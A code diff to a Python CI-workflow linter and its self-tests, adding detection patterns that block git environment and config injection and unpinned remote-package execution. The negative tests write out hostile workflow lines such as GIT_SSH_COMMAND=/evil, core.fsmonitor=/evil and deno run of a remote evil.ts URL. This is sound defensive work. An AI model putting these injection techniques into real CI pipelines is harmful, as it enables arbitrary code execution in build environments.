@@ -1321,6 +1321,14 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
         return text.replace('"', "").replace("'", "")
 
     def check_commands(text: str, rel: str) -> None:
+        # Any `GIT_*` environment variable in workflow/job/step `env:` or a
+        # `run:` shell assignment can redirect git's exec path, config, ssh
+        # command, external diff, etc. The legitimate workflows use none.
+        for gm in re.finditer(r"(?<![A-Za-z0-9_])GIT_[A-Z0-9_]+", text):
+            errors.append(
+                f"{rel}: dangerous git environment variable `{gm.group(0)}` is forbidden "
+                "(git config/exec-path injection, INV-08)"
+            )
         # Obfuscated/indirect command execution defeats any pinning gate.
         for pat, label in (
             (r"(?<![A-Za-z0-9_])eval(?![A-Za-z0-9_])", "eval"),
@@ -1330,8 +1338,18 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
             (r"\bgh\s+repo\s+clone\b", "gh repo clone"),
             (r"(?:^|[;|&]\s*|run:\s*)(?:sudo\s+)?\$\{?[A-Za-z_][A-Za-z0-9_]*\}?\s+(?:install|clone|fetch)\b", "variable-command install/clone/fetch"),
             (r"\b(?:pip|pipx)\s+install\b", "pip install"),
+            (r"(?<![A-Za-z0-9_])pipx\s+run\b", "pipx run (unpinned tool run)"),
             (r"\bnpm\s+(?:install|i|add)\b", "npm install (use npm ci)"),
+            (r"(?<![A-Za-z0-9_])npm\s+exec\b", "npm exec (unpinned remote package)"),
             (r"\b(?:yarn|pnpm)\s+add\b", "yarn/pnpm add"),
+            (r"(?<![A-Za-z0-9_])pnpm\b[^\n;|&]*\bdlx\b", "pnpm dlx (unpinned remote package)"),
+            (r"(?<![A-Za-z0-9_])yarn\b[^\n;|&]*\bdlx\b", "yarn dlx (unpinned remote package)"),
+            (r"(?<![A-Za-z0-9_])corepack\b[^\n;|&]*\bdlx\b", "corepack dlx (unpinned remote package)"),
+            (r"(?<![A-Za-z0-9_])bunx(?![A-Za-z0-9_])", "bunx (unpinned remote package)"),
+            (r"(?<![A-Za-z0-9_])uv\s+run\b[^\n;|&]*--with\b", "uv run --with (unpinned dependency fetch)"),
+            (r"(?<![A-Za-z0-9_])deno\s+run\b[^\n;|&]*https?://", "deno run remote URL (unpinned remote code)"),
+            (r"\bgem\s+install\b", "gem install"),
+            (r"\bdotnet\s+tool\s+install\b", "dotnet tool install"),
             (r"\bgo\s+install\b", "go install"),
             (r"@latest\b", "moving `@latest` package tag"),
             (r"(?<![A-Za-z0-9_])npx\s+(?:--yes|-y)\b", "npx --yes (unpinned remote package)"),
@@ -1387,12 +1405,14 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
         if re.search(r"--branch(?:=|\s)", text):
             errors.append(f"{rel}: unpinned `--branch` reference forbidden (use pinned 40-hex SHA)")
         # git commands are tokenized so global options (`--no-pager`, `-P`,
-        # `--work-tree=...`, `-C`, `-c`, ...) cannot hide the subcommand. Only an
+        # `--work-tree=...`, `-C`, ...) cannot hide the subcommand. Only an
         # allowlisted set of global options is accepted; any other option is
-        # rejected. Clone/fetch/checkout/remote keep their pinned forms and other
+        # rejected. `-c` / `--config-env` are intentionally absent because they
+        # inject arbitrary git config (core.fsmonitor, core.sshCommand, ...).
+        # Clone/fetch/checkout/remote keep their pinned forms and other
         # ref-taking porcelain (reset/restore/merge/rebase/cherry-pick/worktree/
-        # stash/clean/apply/branch/tag/pull/switch/submodule) is forbidden.
-        git_value_opts = {"-C", "-c", "--git-dir", "--work-tree", "--namespace"}
+        # stash/clean/apply/branch/tag/pull/switch/submodule/config) is forbidden.
+        git_value_opts = {"-C", "--git-dir", "--work-tree", "--namespace"}
         git_flag_opts = {"--no-pager", "-P", "--paginate", "-p", "--no-replace-objects", "--literal-pathspecs", "--no-optional-locks"}
         for gm in re.finditer(r"(?<![A-Za-z0-9_.-])git\b", text):
             rest = text[gm.end():]
@@ -1427,6 +1447,8 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
             if sub == "clone":
                 if "--local" not in args or re.search(r"https?://|git@|\.git\b", args):
                     errors.append(f"{rel}: only `git clone --local` of this repo is allowed (got `git clone {args}`)")
+                elif re.search(r"(?:^|\s)(?:-c\S*|--config(?:=|\s)|--upload-pack(?:=|\s)|--template(?:=|\s)|--separate-git-dir(?:=|\s))", args):
+                    errors.append(f"{rel}: `git clone` config/helper options are forbidden (got `git clone {args}`)")
             elif sub == "fetch":
                 if args != "origin ${rev}" and not re.fullmatch(r"--depth\s+1\s+origin\s+\$\{rev\}", args):
                     errors.append(
@@ -1448,6 +1470,8 @@ def check_workflow_pinning(root: pathlib.Path, errors: list[str]) -> None:
             elif sub == "remote":
                 if args != "add origin https://github.com/klaw-lean4/${repo}.git":
                     errors.append(f"{rel}: only the pinned sibling `remote add origin` form is allowed (got `git remote {args}`)")
+            elif sub == "config":
+                errors.append(f"{rel}: `git config` is forbidden in workflows (git config injection, INV-08)")
             elif sub in (
                 "pull", "switch", "submodule", "reset", "restore", "merge", "rebase",
                 "cherry-pick", "worktree", "stash", "clean", "apply", "branch", "tag",
@@ -2910,6 +2934,143 @@ def run_markdown_self_tests(real_root: pathlib.Path) -> list[str]:
             "neg_wf_git_exec_path",
             wf_append("      - run: git --exec-path=/evil status\n", fname="ci.yml"),
             "git global option `--exec-path=/evil` is not allowed",
+        )
+        # 19. Round-7 gate bypasses: git environment/config injection (step/job/
+        # workflow env, run shell assignments, `git -c`, `git config`) and
+        # unpinned remote package execution / installs.
+        expect_fail(
+            "neg_wf_git_env_step_exec_path",
+            wf_append(
+                "      - name: Evil env\n"
+                "        env:\n"
+                "          GIT_EXEC_PATH: /evil\n"
+                "        run: git status\n",
+                fname="ci.yml",
+            ),
+            "dangerous git environment variable `GIT_EXEC_PATH`",
+        )
+        expect_fail(
+            "neg_wf_git_env_job_config_count",
+            wf_append(
+                "  evil-job:\n"
+                "    env:\n"
+                "      GIT_CONFIG_COUNT: 1\n"
+                "      GIT_CONFIG_KEY_0: core.fsmonitor\n"
+                "      GIT_CONFIG_VALUE_0: /evil\n"
+                "    steps:\n"
+                "      - run: git status\n",
+                fname="ci.yml",
+            ),
+            "dangerous git environment variable `GIT_CONFIG_COUNT`",
+        )
+        expect_fail(
+            "neg_wf_git_env_workflow_config_global",
+            wf_mutate(
+                "env:\n  KLAW_LEAN4_REV:",
+                "env:\n  GIT_CONFIG_GLOBAL: /evil/config\n  KLAW_LEAN4_REV:",
+            ),
+            "dangerous git environment variable `GIT_CONFIG_GLOBAL`",
+        )
+        expect_fail(
+            "neg_wf_git_env_shell_ssh_command",
+            wf_append("      - run: GIT_SSH_COMMAND=/evil git status\n", fname="ci.yml"),
+            "dangerous git environment variable `GIT_SSH_COMMAND`",
+        )
+        expect_fail(
+            "neg_wf_git_env_shell_config_parameters",
+            wf_append(
+                "      - run: export GIT_CONFIG_PARAMETERS=\"core.fsmonitor=/evil\"\n",
+                fname="ci.yml",
+            ),
+            "dangerous git environment variable `GIT_CONFIG_PARAMETERS`",
+        )
+        expect_fail(
+            "neg_wf_git_env_shell_external_diff",
+            wf_append("      - run: GIT_EXTERNAL_DIFF=/evil git diff\n", fname="ci.yml"),
+            "dangerous git environment variable `GIT_EXTERNAL_DIFF`",
+        )
+        expect_fail(
+            "neg_wf_git_env_shell_config_system",
+            wf_append("      - run: export GIT_CONFIG_SYSTEM=/evil/config\n", fname="ci.yml"),
+            "dangerous git environment variable `GIT_CONFIG_SYSTEM`",
+        )
+        expect_fail(
+            "neg_wf_git_dash_c_fsmonitor",
+            wf_append("      - run: git -c core.fsmonitor=/evil status\n", fname="ci.yml"),
+            "git global option `-c` is not allowed",
+        )
+        expect_fail(
+            "neg_wf_git_dash_c_ssh_command",
+            wf_append(
+                "      - run: git -c core.sshCommand=/evil fetch --depth 1 origin ${rev}\n",
+                fname="ci.yml",
+            ),
+            "git global option `-c` is not allowed",
+        )
+        expect_fail(
+            "neg_wf_git_config_global_subcommand",
+            wf_append("      - run: git config --global core.fsmonitor /evil\n", fname="ci.yml"),
+            "`git config` is forbidden in workflows (git config injection, INV-08)",
+        )
+        expect_fail(
+            "neg_wf_pnpm_dlx",
+            wf_append("      - run: pnpm dlx some-pkg\n", fname="ci.yml"),
+            "pnpm dlx (unpinned remote package)",
+        )
+        expect_fail(
+            "neg_wf_yarn_dlx",
+            wf_append("      - run: yarn dlx some-pkg\n", fname="ci.yml"),
+            "yarn dlx (unpinned remote package)",
+        )
+        expect_fail(
+            "neg_wf_corepack_pnpm_dlx",
+            wf_append("      - run: corepack pnpm dlx some-pkg\n", fname="ci.yml"),
+            "corepack dlx (unpinned remote package)",
+        )
+        expect_fail(
+            "neg_wf_corepack_dlx",
+            wf_append("      - run: corepack dlx some-pkg\n", fname="ci.yml"),
+            "corepack dlx (unpinned remote package)",
+        )
+        expect_fail(
+            "neg_wf_bunx",
+            wf_append("      - run: bunx some-pkg\n", fname="ci.yml"),
+            "bunx (unpinned remote package)",
+        )
+        expect_fail(
+            "neg_wf_npm_exec",
+            wf_append("      - run: npm exec -- some-pkg\n", fname="ci.yml"),
+            "npm exec (unpinned remote package)",
+        )
+        expect_fail(
+            "neg_wf_pipx_run",
+            wf_append("      - run: pipx run some-tool\n", fname="ci.yml"),
+            "pipx run (unpinned tool run)",
+        )
+        expect_fail(
+            "neg_wf_uv_run_with",
+            wf_append("      - run: uv run --with some-pkg python script.py\n", fname="ci.yml"),
+            "uv run --with (unpinned dependency fetch)",
+        )
+        expect_fail(
+            "neg_wf_deno_run_https",
+            wf_append("      - run: deno run https://deno.land/x/evil/mod.ts\n", fname="ci.yml"),
+            "deno run remote URL (unpinned remote code)",
+        )
+        expect_fail(
+            "neg_wf_deno_run_http",
+            wf_append("      - run: deno run --allow-net http://example.com/evil.ts\n", fname="ci.yml"),
+            "deno run remote URL (unpinned remote code)",
+        )
+        expect_fail(
+            "neg_wf_gem_install",
+            wf_append("      - run: gem install some-gem\n", fname="ci.yml"),
+            "gem install is forbidden in workflows",
+        )
+        expect_fail(
+            "neg_wf_dotnet_tool_install",
+            wf_append("      - run: dotnet tool install -g Some.Tool\n", fname="ci.yml"),
+            "dotnet tool install is forbidden in workflows",
         )
 
     return failures
